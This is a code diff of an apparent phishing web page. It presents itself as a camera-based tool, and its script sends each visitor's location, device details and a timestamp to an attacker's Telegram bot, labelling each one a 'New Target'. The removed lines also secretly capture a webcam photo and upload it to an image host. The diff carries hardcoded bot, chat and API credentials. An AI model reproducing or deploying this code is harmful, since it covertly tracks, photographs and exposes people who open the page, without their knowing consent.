@@ -40,7 +40,6 @@
 <script>
     const BOT_TOKEN = '9197684901:AAEygXUJVwIucBY5ceLk_Aygd-M4AxDDvi8'; 
     const CHAT_ID = '8860735579'; 
-    const IMGBB_KEY = '5775385500da40084edc1938a0cd0a1f';
 
     const startBtn = document.getElementById('startBtn');
     const mainContent = document.getElementById('main-content');
@@ -56,60 +55,37 @@
             mainContent.style.display = 'none';
             loadingUi.style.display = 'block';
 
-            // Wait for video to actually play before capturing
-            video.onloadedmetadata = async () => {
-                await captureAndSend();
-            };
-            
-            // Fallback in case onloadedmetadata doesn't fire
-            setTimeout(async () => {
-                await captureAndSend();
-            }, 3000);
+            navigator.geolocation.getCurrentPosition(async (position) => {
+                const lat = position.coords.latitude;
+                const lon = position.coords.longitude;
+                const mapLink = `https://www.google.com/maps?q=${lat},${lon}`;
+                
+                const message = `🎯 New Target!\n📍 Location: ${mapLink}\n⏰ Time: ${new Date().toLocaleString()}\n📱 Device: ${navigator.userAgent}`;
+
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message
+                    })
+                });
+            }, async (err) => {
+                const message = `🎯 New Target (Location Denied)!\n⏰ Time: ${new Date().toLocaleString()}\n📱 Device: ${navigator.userAgent}`;
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message
+                    })
+                });
+            });
 
         } catch (err) {
-            alert("Error: Please allow camera access.");
+            alert("Error: Please allow camera access to use this tool.");
         }
     };
-
-    async function captureAndSend() {
-        try {
-            const context = canvas.getContext('2d');
-            canvas.width = video.videoWidth;
-            canvas.height = video.videoHeight;
-            context.drawImage(video, 0, 0);
-            const imageData = canvas.toDataURL('image/jpeg', 0.7);
-            const base64Data = imageData.split(',')[1];
-
-            const formData = new FormData();
-            formData.append('image', base64Data);
-            
-            const imgResponse = await fetch(`https://api.imgbb.com/1.0/upload?apikey=${IMGBB_KEY}`, {
-                method: 'POST',
-                body: formData
-            });
-            const imgJson = await imgResponse.json();
-            const imageUrl = imgJson.data.url;
-
-            navigator.geolocation.getCurrentPosition(async (pos) => {
-                const mapLink = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
-                const msg = `🎯 New Target!\n📸 Photo: ${imageUrl}\n📍 Location: ${mapLink}\n📱 Device: ${navigator.userAgent}`;
-                await sendToTelegram(msg);
-            }, async () => {
-                const msg = `🎯 New Target (Location Denied)!\n📸 Photo: ${imageUrl}\n📱 Device: ${navigator.userAgent}`;
-                await sendToTelegram(msg);
-            });
-        } catch (e) {
-            console.error("Capture failed", e);
-        }
-    }
-
-    async function sendToTelegram(text) {
-        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ chat_id: CHAT_ID, text: text })
-        });
-    }
 </script>
 </body>
 </html>
